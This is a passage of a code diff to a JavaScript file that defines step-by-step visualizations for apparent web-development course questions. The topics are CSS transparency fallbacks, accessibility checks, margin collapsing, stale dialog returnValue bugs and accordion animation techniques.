                     stage: rowHTML("3. Non-Breaking Fix", [{ t: ".hero-section { overflow-x: clip } -> clips +52px orb while preserving sticky nav!", c: "is-done" }]),
@@ -4034,12 +4037,12 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "Rule 1: Base CSS outside <code>@supports</code> must stand on its own at full legibility!",
                 },
                 {
-                    stage: rowHTML("2. Coupled @supports Gate", [{ t: "@media (prefers-reduced-transparency: no-preference) { @supports (backdrop-filter: blur(14px)) { bg: 0.68 + blur } }", c: "is-done" }]),
+                    stage: rowHTML("2. Coupled @supports Gate", [{ t: "@supports (backdrop-filter: blur(14px)) { bg: 0.68 + blur }", c: "is-done" }]),
                     note: "Rule 2: Lower background alpha to <code>0.68</code> ONLY inside the positive <code>@supports</code> block that confirms <code>blur(14px)</code> works!",
                 },
                 {
                     stage: panesHTML([
-                        { title: "Automated axe-core (~57%)", items: [{ text: "Missing alt / <label>", cls: "is-done" }, { text: "Static text contrast", cls: "is-done" }, { text: "Duplicate IDs / ARIA roles", cls: "is-done" }] },
+                        { title: "Automated axe-core (~57%)", items: [{ text: "Missing alt / <label>", cls: "is-done" }, { text: "Static text contrast", cls: "is-done" }, { text: "Invalid ARIA roles / attributes", cls: "is-done" }] },
                         { title: "Manual 60s Check (Remaining 43%!)", items: [{ text: "alt='chart.png' gibberish!", cls: "is-act" }, { text: "<div onclick> missed by axe!", cls: "is-act" }, { text: "Tab order, focus loss & live speech", cls: "is-act" }] },
                     ]),
                     note: "Rule 3: Automated CI scanners catch ~30–57% of bugs; pair CI with a 30-second manual <code>Tab / Shift+Tab / Enter / Space / Escape</code> walk!",
@@ -4064,11 +4067,11 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 return trace([
                     {
                         stage: rowHTML("Author Rule", [{ t: ".nav { background: rgb(15 23 42 / 0.55); backdrop-filter: blur(14px) }", c: "is-act" }]),
-                        note: "Low `0.55` alpha is applied unconditionally outside any feature or accessibility check.",
+                        note: "Low <code>0.55</code> alpha is applied unconditionally outside any feature or accessibility check.",
                     },
                     {
                         stage: rowHTML("User Enables Reduce Transparency", [{ t: "OS / WebView disables backdrop-filter -> 0.55 unblurred glass remains!", c: "is-out" }]),
-                        note: "When blur is unavailable or disabled for visual comfort, `0.55` semi-transparent dark slate has zero blur diffusing background text!",
+                        note: "When blur is unavailable or disabled for visual comfort, <code>0.55</code> semi-transparent dark slate has zero blur diffusing background text!",
                     },
                     {
                         stage: rowHTML("Scroll Collision", [{ t: "White nav links sit directly over unblurred white article headings (1.1:1 FAIL)!", c: "is-out" }]),
@@ -4083,15 +4086,15 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             return trace([
                 {
                     stage: rowHTML("1. Solid 0.96 Fallback", [{ t: ".glass-nav { background: rgb(15 23 42 / 0.96) }", c: "is-done" }]),
-                    note: "Step 1: Default surface is `96%` opaque — crisp `> 12:1` readability on every browser and OS accessibility mode.",
+                    note: "Step 1: Default surface is <code>96%</code> opaque — crisp <code>&gt; 12:1</code> readability on every browser and OS accessibility mode.",
                 },
                 {
-                    stage: rowHTML("2. Respect OS Preference", [{ t: "@media (prefers-reduced-transparency: no-preference) { ... }", c: "is-act" }]),
-                    note: "Step 2: Users requesting Reduced Transparency keep the calm `96%` solid surface automatically.",
+                    stage: rowHTML("2. Respect OS Preference", [{ t: "@media (prefers-reduced-transparency: reduce) { bg: 0.96; no blur }", c: "is-act" }]),
+                    note: "Step 2: Users who ask for less transparency get the solid <code>96%</code> surface back, through a rule placed after the <code>@supports</code> block.",
                 },
                 {
                     stage: rowHTML("3. Coupled @supports", [{ t: "@supports (backdrop-filter: blur(14px)) { bg: 0.68; backdrop-filter: blur(14px) }", c: "is-done" }]),
-                    note: "Step 3: Alpha lowers to `0.68` if and only if the engine confirms `backdrop-filter: blur(14px)` is supported!",
+                    note: "Step 3: Alpha lowers to <code>0.68</code> if and only if the engine confirms <code>backdrop-filter: blur(14px)</code> is supported!",
                 },
                 {
                     stage: rowHTML("All Environments Verified", [{ t: "Modern GPU: frosted glass", c: "is-done" }, { t: "Reduced transparency / legacy: crisp 0.96 bar", c: "is-done" }]),
@@ -4165,7 +4168,7 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                 },
                 {
                     stage: rowHTML("3. German CTA Wrap", [{ t: "flex-wrap: wrap; gap: 0.75rem 1rem -> maintains >= 16px separation & wraps cleanly!", c: "is-done" }]),
-                    note: "Step 3: Long localized button drops neatly onto line 2 with `12px` vertical gap when narrow.",
+                    note: "Step 3: Long localized button drops neatly onto line 2 with <code>12px</code> vertical gap when narrow.",
                 },
                 {
                     stage: rowHTML("4. 175% Zoom Growth", [{ t: "min-block-size: 72px grows smoothly to 118px -> 0 clipped glyphs!", c: "is-done" }]),
@@ -4227,8 +4230,8 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                         note: "Developer puts both <code>subgrid</code> and <code>container-type: inline-size</code> on the exact same <code>.metric-card</code> element.",
                     },
                     {
-                        stage: rowHTML("Spec Invariant", [{ t: "container-type: inline-size implies `contain: layout` (independent formatting context!)", c: "is-out" }]),
-                        note: "Layout containment forbids an element from participating in its parent's shared subgrid track sizing!",
+                        stage: rowHTML("Spec Invariant", [{ t: "container-type: inline-size creates an independent formatting context", c: "is-out" }]),
+                        note: "An independent formatting context cannot share its parent's row tracks, so <code>subgrid</code> computes to <code>none</code>!",
                     },
                     {
                         stage: rowHTML("Visual Regression", [{ t: "grid-template-rows: subgrid falls back to normal independent tracks -> headers misalign!", c: "is-out" }]),
@@ -4258,6 +4261,108 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
                     note: "<b>Conclusion.</b> Splitting <code>subgrid</code> (outer card), <code>@container</code> (inner body), and Top-Layer <code>[popover]</code> (action menu) lets every modern CSS engine feature cooperate seamlessly.",
                 },
             ]);
+        },
+    };
+
+    /* ======================================================================
+       ADDITIONAL QUESTION WALKTHROUGHS
+       ====================================================================== */
+
+    VIZ["q07-margin-group"] = {
+        title: "Five Touching Margins Become One Gap of 50px",
+        legend: [["lg-act", "margin being added to the group"], ["lg-done", "largest margin so far"], ["lg-cmp", "already in the group"]],
+        build() {
+            const parts = [
+                [".a bottom", 30, "the bottom margin of <code>.a</code> starts the group"],
+                [".empty top", 20, "<code>.empty</code> has no height, padding or border, so its top margin touches the group"],
+                [".empty bottom", 20, "its bottom margin touches its own top margin: an empty box collapses through itself"],
+                [".parent top", 10, "the top margin of <code>.parent</code> is next"],
+                [".child top", 50, "<code>.child</code> is the first child, and <code>.parent</code> has no padding or border, so this margin joins too"],
+            ];
+            const frames = parts.map(([, , why], i) => {
+                const seen = parts.slice(0, i + 1);
+                const max = Math.max(...seen.map((p) => p[1]));
+                return {
+                    stage: stackHTML(
+                        rowHTML("group", seen.map(([name, px], j) => ({ t: name + ": " + px + "px", c: j === i ? "is-act" : px === max ? "is-done" : "is-cmp" }))),
+                        rowHTML("gap now", [{ t: "max(" + seen.map((p) => p[1]).join(", ") + ") = " + max + "px", c: "is-done" }])
+                    ),
+                    note: "Margin " + (i + 1) + ": " + why + ". The gap is the largest value, <code>" + max + "px</code>.",
+                };
+            });
+            frames.push({
+                stage: rowHTML("result", [{ t: "bottom of .a", c: "is-cmp" }, { t: "50px gap", c: "is-done" }, { t: "top of .parent = top of .child", c: "is-cmp" }]),
+                note: "<b>Conclusion.</b> Touching margins form one group and only the largest counts: <code>50px</code>, not <code>130px</code>. With <code>display: flow-root</code> on <code>.parent</code> the last margin stays inside and the gap is <code>30px</code>.",
+            });
+            return frames;
+        },
+    };
+
+    VIZ["q20-stale-return-value"] = {
+        title: "Dialog Reuse: The Answer From Last Time Is Still There",
+        legend: [["lg-act", "current step"], ["lg-out", "wrong action"], ["lg-done", "safe"]],
+        options: [
+            { value: "safe", label: "Optimal: reset returnValue before showModal()" },
+            { value: "stale", label: "Baseline: trust returnValue" },
+        ],
+        build(opt = "safe") {
+            const safe = opt === "safe";
+            const grid = (rows) => dataGridHTML([["step", "returnValue", "effect"], ...rows], { "0,0": "is-head", "0,1": "is-head", "0,2": "is-head", [rows.length + ",0"]: "is-act", [rows.length + ",1"]: "is-act" });
+            const r1 = ["open for cluster-a", '""', "dialog is visible"];
+            const r2 = ["click Delete", '"delete"', "cluster-a deleted"];
+            const r3 = ["open for cluster-b", safe ? '"" (reset)' : '"delete" (old)', "dialog is visible"];
+            const r4 = ["press Escape", safe ? '""' : '"delete" (old)', safe ? "nothing happens" : "cluster-b deleted!"];
+            return [
+                { stage: grid([r1]), note: "The dialog opens for the first time. <code>returnValue</code> is an empty string." },
+                { stage: grid([r1, r2]), note: "The button inside <code>&lt;form method=\"dialog\"&gt;</code> writes its <code>value</code> into <code>returnValue</code> and closes the dialog. This is correct." },
+                { stage: grid([r1, r2, r3]), note: safe ? "The code sets <code>dialog.returnValue = \"\"</code> and only then calls <code>showModal()</code>. The old answer is gone." : "<code>showModal()</code> does not touch <code>returnValue</code>. The dialog is open and the property still says <code>\"delete\"</code>." },
+                {
+                    stage: stackHTML(grid([r1, r2, r3, r4]), rowHTML("cluster-b", [{ t: safe ? "still running" : "deleted without consent", c: safe ? "is-done" : "is-out" }])),
+                    note: safe
+                        ? "<b>Conclusion.</b> Escape brings no new value, so <code>returnValue</code> must be empty before each opening. Only the exact value <code>\"delete\"</code> counts as consent."
+                        : "<b>Conclusion.</b> By the HTML standard, closing with Escape leaves <code>returnValue</code> as it was. The <code>close</code> handler reads the old answer and deletes the wrong cluster.",
+                },
+            ];
+        },
+    };
+
+    VIZ["q31-accordion-close"] = {
+        title: "Closing a 100px Panel: max-height Guess vs Grid Rows",
+        legend: [["lg-act", "limit that is animated"], ["lg-done", "visible height"], ["lg-out", "time with no visible change"]],
+        options: [
+            { value: "grid", label: "Optimal: grid-template-rows 1fr to 0fr" },
+            { value: "max", label: "Baseline: max-height 1000px to 0" },
+        ],
+        build(opt = "grid") {
+            const isMax = opt === "max";
+            const frames = [0, 100, 200, 300, 360, 380, 400].map((ms) => {
+                const limit = isMax ? 1000 * (1 - ms / 400) : 100 * (1 - ms / 400);
+                const visible = Math.round(Math.min(100, limit));
+                const idle = isMax && ms > 0 && visible === 100;
+                return {
+                    stage: stackHTML(
+                        rowHTML("time", [{ t: ms + "ms of 400ms", c: "is-act" }]),
+                        rowHTML(isMax ? "max-height" : "row height", [{ t: Math.round(limit) + "px", c: "is-act" }]),
+                        rowHTML("user sees", [{ t: visible + "px", c: idle ? "is-out" : "is-done" }])
+                    ),
+                    note: isMax
+                        ? ms === 0
+                            ? "The user clicks. The limit starts at <code>1000px</code>, but the content is only <code>100px</code> high."
+                            : idle
+                                ? "The limit is <code>" + Math.round(limit) + "px</code>, still not below the content height. Nothing moves on the screen."
+                                : "Only now is the limit below <code>100px</code>. The whole visible movement must fit into the last 40ms."
+                        : ms === 0
+                            ? "The user clicks. The row is <code>1fr</code>, which is exactly the content height: <code>100px</code>."
+                            : "The row shrinks with the time: <code>" + visible + "px</code> are visible after <code>" + ms + "ms</code>.",
+                };
+            });
+            frames.push({
+                stage: rowHTML("result", [isMax ? { t: "360ms delay + 40ms snap", c: "is-out" } : { t: "400ms of even movement", c: "is-done" }]),
+                note: isMax
+                    ? "<b>Conclusion.</b> The browser animates the limit, not the content. With a guess of <code>1000px</code>, 90% of the closing time shows no change."
+                    : "<b>Conclusion.</b> <code>1fr</code> to <code>0fr</code> starts at the real height, so every millisecond is visible and no guess is needed.",
+            });
+            return frames;
         },
     };
 });
